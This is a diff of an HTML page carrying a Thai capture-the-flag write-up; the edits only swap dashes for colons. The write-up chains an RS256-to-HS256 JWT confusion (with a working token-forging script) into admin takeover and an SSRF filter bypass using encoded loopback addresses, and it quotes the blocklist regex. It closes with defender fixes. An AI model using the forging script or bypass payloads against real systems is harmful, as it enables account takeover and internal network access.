@@ -187,7 +187,7 @@ html.lang-en .lb[lang="en"]{display:block}
 <p><strong>เส้นทางสั้น ๆ:</strong> แจก public key → เอาไปปลอม token admin (JWT confusion) → ใช้สิทธิ์ admin เปิด importer (SSRF) → เลี่ยง host filter → อ่าน service ภายใน → flag</p>
 <p>bug สองตัว (JWT confusion + SSRF) แยกกันดูไม่ถึงตาย พอร้อยกันกลายเป็น critical</p>
 <hr/>
-<h2>ขั้นที่ 0 — Recon (สำรวจพื้นที่)</h2>
+<h2>ขั้นที่ 0: Recon (สำรวจพื้นที่)</h2>
 <p><strong>เป้าหมาย:</strong> เข้าใจว่าแอปทำงานยังไง มี auth แบบไหน มี endpoint อะไรซ่อนอยู่</p>
 <p>login ด้วยบัญชีทดลอง <code>demo</code> / <code>demo12345</code> แล้วเปิด dashboard มาส่อง HTML / client-side JS จะเจอ <code>&lt;script&gt;</code> block ที่เป็นเอกสารของ staff tooling เขียนไว้ชัด ๆ:</p>
 <pre><code>// Auth: sessions use a signed JWT cookie. Tokens are RS256; you can fetch
@@ -198,11 +198,11 @@ html.lang-en .lb[lang="en"]{display:block}
 //     POST /api/notes/import   body {"url":"https://..."}
 //   Restricted to the admin account; external hosts only (loopback,
 //   link-local and metadata targets are blocked).</code></pre>
-<p><strong>สิ่งที่ได้จาก recon — สองเบาะแส:</strong></p>
+<p><strong>สิ่งที่ได้จาก recon สองเบาะแส:</strong></p>
 <table><thead><tr><th>เบาะแส</th><th>หมายความว่า</th></tr></thead><tbody><tr><td>token เป็น <strong>RS256</strong> + มี <code>GET /api/auth/key</code> แจก key</td><td>มีช่องให้เล่นกับ JWT verification</td></tr><tr><td><code>POST /api/notes/import</code> ให้ server fetch URL แต่เฉพาะ admin + บล็อก loopback</td><td>กลิ่น SSRF ชัด แต่ติดสองด่าน</td></tr></tbody></table>
 <p>สองด่านที่ต้องผ่าน: <strong>(1)</strong> ต้องเป็น admin ก่อน <strong>(2)</strong> ต้องเลี่ยง host filter</p>
 <hr/>
-<h2>ขั้นที่ 1 — ดึง RS256 public key</h2>
+<h2>ขั้นที่ 1: ดึง RS256 public key</h2>
 <p><strong>เป้าหมาย:</strong> เอา key ที่เซิร์ฟเวอร์ใช้ verify token</p>
 <p><strong>คำสั่ง:</strong></p>
 <pre><code>curl -s http://TARGET:3000/api/auth/key</code></pre>
@@ -211,15 +211,15 @@ html.lang-en .lb[lang="en"]{display:block}
   "alg": "RS256",
   "publicKey": "-----BEGIN PUBLIC KEY-----\nMIIBIjANBgkqhkiG9w0...\n-----END PUBLIC KEY-----\n"
 }</code></pre>
-<p><strong>ทำไมสำคัญ:</strong> การแจก public key ออกมา <em>ไม่ใช่</em> บั๊กในตัวเอง — public key ควรเป็นของสาธารณะอยู่แล้ว บั๊กจริงอยู่ที่ฝั่ง verify (ขั้นถัดไป) แต่เราต้องมี key ตัวนี้ <strong>เป๊ะ ๆ ทุก byte</strong> (รวม <code>-----BEGIN-----</code>, <code>-----END-----</code> และ <code>\n</code> ท้าย) เพื่อเอาไปใช้ปลอม token เซฟไว้เป็น <code>pub.pem</code></p>
+<p><strong>ทำไมสำคัญ:</strong> การแจก public key ออกมา <em>ไม่ใช่</em> บั๊กในตัวเอง public key ควรเป็นของสาธารณะอยู่แล้ว บั๊กจริงอยู่ที่ฝั่ง verify (ขั้นถัดไป) แต่เราต้องมี key ตัวนี้ <strong>เป๊ะ ๆ ทุก byte</strong> (รวม <code>-----BEGIN-----</code>, <code>-----END-----</code> และ <code>\n</code> ท้าย) เพื่อเอาไปใช้ปลอม token เซฟไว้เป็น <code>pub.pem</code></p>
 <hr/>
-<h2>ขั้นที่ 2 — ปลอม token admin (JWT confusion)</h2>
+<h2>ขั้นที่ 2: ปลอม token admin (JWT confusion)</h2>
 <p><strong>เป้าหมาย:</strong> สร้าง JWT ที่ payload เป็น <code>admin</code> และเซิร์ฟเวอร์ยอม verify ผ่าน</p>
-<p><strong>หลักการ — ช่องโหว่ RS256 → HS256 confusion:</strong></p>
+<p><strong>หลักการ ช่องโหว่ RS256 → HS256 confusion:</strong></p>
 <ul><li><strong>RS256</strong> = asymmetric: เซ็นด้วย <em>private</em> key, verify ด้วย <em>public</em> key</li><li><strong>HS256</strong> = symmetric (HMAC): ใช้ key <em>ตัวเดียวกัน</em> ทั้งเซ็นและ verify</li></ul>
 <p>เซิร์ฟเวอร์เซ็นด้วย RS256 แต่ตอน verify เขียนพลาดเป็น <code>jwt.verify(token, PUBLIC_KEY, { algorithms: ['RS256','HS256'] })</code> คือยอมรับทั้งสอง algorithm โดยส่ง public key ตัวเดิมเข้าไป</p>
 <p>ผลคือ ถ้าเราส่ง token ที่ header บอกว่า <code>alg: HS256</code> เซิร์ฟเวอร์จะเอา <strong>public key (ที่เรารู้)</strong> มาใช้เป็น HMAC secret ตรวจลายเซ็น → เราเซ็นเองได้ เพราะ secret อยู่ในมือเราแล้วจากขั้นที่ 1</p>
-<p><strong>คำสั่ง (forge แบบไม่พึ่ง library — เลี่ยงปัญหา lib รุ่นใหม่บล็อกท่านี้):</strong></p>
+<p><strong>คำสั่ง (forge แบบไม่พึ่ง library เลี่ยงปัญหา lib รุ่นใหม่บล็อกท่านี้):</strong></p>
 <pre><code>// forge.js
 const crypto = require('crypto');
 const pub = require('fs').readFileSync('pub.pem', 'utf8'); // bytes เป๊ะจากขั้นที่ 1
@@ -236,7 +236,7 @@ console.log(header + '.' + payload + '.' + sig);</code></pre>
 # eyJhbGci...  ← token admin ปลอม</code></pre>
 <blockquote><p><strong>จุดพลาดที่พบบ่อยที่สุด:</strong> ใช้ bytes ของ PEM ไม่ตรง (ตัด <code>\n</code> ท้ายออก หรือ copy มาไม่ครบ header/footer) → HMAC ไม่ตรง → verify ไม่ผ่าน ต้องใช้ค่าจาก field <code>publicKey</code> ดิบ ๆ ตามที่ API คืนมาเป๊ะ</p></blockquote>
 <hr/>
-<h2>ขั้นที่ 3 — ยืนยัน Account Takeover</h2>
+<h2>ขั้นที่ 3: ยืนยัน Account Takeover</h2>
 <p><strong>เป้าหมาย:</strong> พิสูจน์ว่า token ปลอมใช้ได้จริง และเราเป็น admin</p>
 <p><strong>คำสั่ง:</strong></p>
 <pre><code>TOKEN=$(node forge.js)
@@ -246,7 +246,7 @@ curl -s -o /dev/null -w 'dashboard: %{http_code}\n' \
 <pre><code>dashboard: 200</code></pre>
 <p>ได้ <strong>200</strong> = token ผ่าน verify และเราเข้าในฐานะ admin แล้ว นี่คือ account takeover เต็มรูปแบบ (P1 ในตัวเอง) ตอนนี้สิทธิ์ admin ปลดล็อก importer ให้เรา</p>
 <hr/>
-<h2>ขั้นที่ 4 — ลอง SSRF ตรง ๆ แล้วโดนบล็อก</h2>
+<h2>ขั้นที่ 4: ลอง SSRF ตรง ๆ แล้วโดนบล็อก</h2>
 <p><strong>เป้าหมาย:</strong> ใช้ importer ให้ server ยิงไป service ภายใน</p>
 <p><strong>คำสั่ง (ลองตรง ๆ ก่อน):</strong></p>
 <pre><code>curl -s -b "token=$TOKEN" -X POST http://TARGET:3000/api/notes/import \
@@ -258,9 +258,9 @@ curl -s -o /dev/null -w 'dashboard: %{http_code}\n' \
 <pre><code>/(localhost|127\.0\.0\.1|0\.0\.0\.0|169\.254\.169\.254|\[::1\]|\bmetadata\b)/i</code></pre>
 <p><code>"127.0.0.1"</code> match pattern → ถูกปัด นี่คือจุดอ่อน: มันกรองที่ <em>ระดับข้อความ</em> ไม่ใช่ที่ <em>ระดับ IP จริง</em></p>
 <hr/>
-<h2>ขั้นที่ 5 — เลี่ยง filter คว้า flag</h2>
+<h2>ขั้นที่ 5: เลี่ยง filter คว้า flag</h2>
 <p><strong>เป้าหมาย:</strong> เขียน URL ที่ไม่ match pattern แต่ <code>fetch()</code> ยังวิ่งไป <code>127.0.0.1</code> อยู่ดี</p>
-<p><strong>หลักการ:</strong> <code>fetch()</code> ของ Node ใช้ WHATWG URL parser ซึ่ง <strong>normalize IPv4 แบบย่อ</strong> ให้เอง — <code>127.1</code> ถูกขยายเป็น <code>127.0.0.1</code> ตอนเชื่อมต่อจริง แต่สตริง <code>"127.1"</code> ไม่ match pattern ข้างบนสักตัว → เลี่ยง filter ได้</p>
+<p><strong>หลักการ:</strong> <code>fetch()</code> ของ Node ใช้ WHATWG URL parser ซึ่ง <strong>normalize IPv4 แบบย่อ</strong> ให้เอง <code>127.1</code> ถูกขยายเป็น <code>127.0.0.1</code> ตอนเชื่อมต่อจริง แต่สตริง <code>"127.1"</code> ไม่ match pattern ข้างบนสักตัว → เลี่ยง filter ได้</p>
 <p><strong>คำสั่ง:</strong></p>
 <pre><code>curl -s -b "token=$TOKEN" -X POST http://TARGET:3000/api/notes/import \
   -H "Content-Type: application/json" \
@@ -271,7 +271,7 @@ curl -s -o /dev/null -w 'dashboard: %{http_code}\n' \
   "status": 200,
   "content": "WTCTT2026{rs256_hs256_c0nfus10n_th3n_ssrf_t0_1nt3rn4l_svc}"
 }</code></pre>
-<p>server วิ่งไปที่ <code>127.0.0.1:9000</code> (service ภายในที่ถือ flag) เอา response กลับมาเก็บเป็นต้นฉบับให้เราอ่าน — <strong>flag หลุด</strong> 🎉</p>
+<p>server วิ่งไปที่ <code>127.0.0.1:9000</code> (service ภายในที่ถือ flag) เอา response กลับมาเก็บเป็นต้นฉบับให้เราอ่าน <strong>flag หลุด</strong> 🎉</p>
 <p><strong>รูปแบบย่ออื่นที่ใช้แทนกันได้:</strong></p>
 <table><thead><tr><th>เขียนเป็น</th><th>fetch ตีความเป็น</th></tr></thead><tbody><tr><td><code>http://127.1:9000</code></td><td><code>127.0.0.1:9000</code></td></tr><tr><td><code>http://2130706433:9000</code></td><td><code>127.0.0.1:9000</code> (decimal)</td></tr><tr><td><code>http://0x7f000001:9000</code></td><td><code>127.0.0.1:9000</code> (hex)</td></tr><tr><td><code>http://[::ffff:127.0.0.1]:9000</code></td><td>loopback ผ่าน IPv4-mapped IPv6</td></tr></tbody></table>
 <hr/>
@@ -307,7 +307,7 @@ console.log('FLAG:', r.content);</code></pre>
 <h2>บทเรียน / วิธีแก้ (ฝั่ง defender)</h2>
 <ol><li><strong>JWT verify ต้อง fix algorithm ตัวเดียว</strong> อย่ายอมรับทั้ง RS256 และ HS256 พร้อมกันกับ key เดียว ถ้าใช้ RS256 ให้ตั้ง <code>algorithms: ['RS256']</code> เท่านั้น การผสม asymmetric กับ symmetric ด้วย key ร่วมกันคือต้นเหตุ confusion (<code>jsonwebtoken</code> v9+ บล็อกการเอา asymmetric key ไปใช้กับ HMAC ให้เองแล้ว)</li><li><strong>อย่ากรอง SSRF ด้วย string blocklist</strong> ให้ resolve host เป็น IP จริงก่อน แล้วเช็คกับช่วง private / loopback / link-local (<code>127.0.0.0/8</code>, <code>169.254.0.0/16</code>, <code>::1</code>, ฯลฯ) ที่ <strong>ระดับ IP</strong> ไม่ใช่ระดับข้อความ และระวัง redirect ที่พาออกนอกทางด้วย</li><li><strong>แยก network ของ service ภายใน</strong> อย่าให้ service ที่ถือ secret เข้าถึงได้จาก process ที่รับ input ภายนอก การที่แอปยิงถึง <code>127.0.0.1:9000</code> ได้คือเงื่อนไขที่ทำให้ SSRF มีผลจริง</li></ol>
 <hr/>
-<p><em>โจทย์นี้ออกแบบให้แก้ได้แบบ black-box (ผู้เล่นได้แค่ URL ไม่ได้ source) ทุก hop ต้องใช้ความเข้าใจ ไม่ใช่การ fuzz สุ่มเอา — JWT confusion, การใช้ PEM bytes เป๊ะ ๆ เป็น HMAC secret, และการเลี่ยง SSRF filter ด้วย WHATWG IPv4 normalization</em></p>
+<p><em>โจทย์นี้ออกแบบให้แก้ได้แบบ black-box (ผู้เล่นได้แค่ URL ไม่ได้ source) ทุก hop ต้องใช้ความเข้าใจ ไม่ใช่การ fuzz สุ่มเอา JWT confusion, การใช้ PEM bytes เป๊ะ ๆ เป็น HMAC secret, และการเลี่ยง SSRF filter ด้วย WHATWG IPv4 normalization</em></p>
 </div>
 
 <div class="share-section">
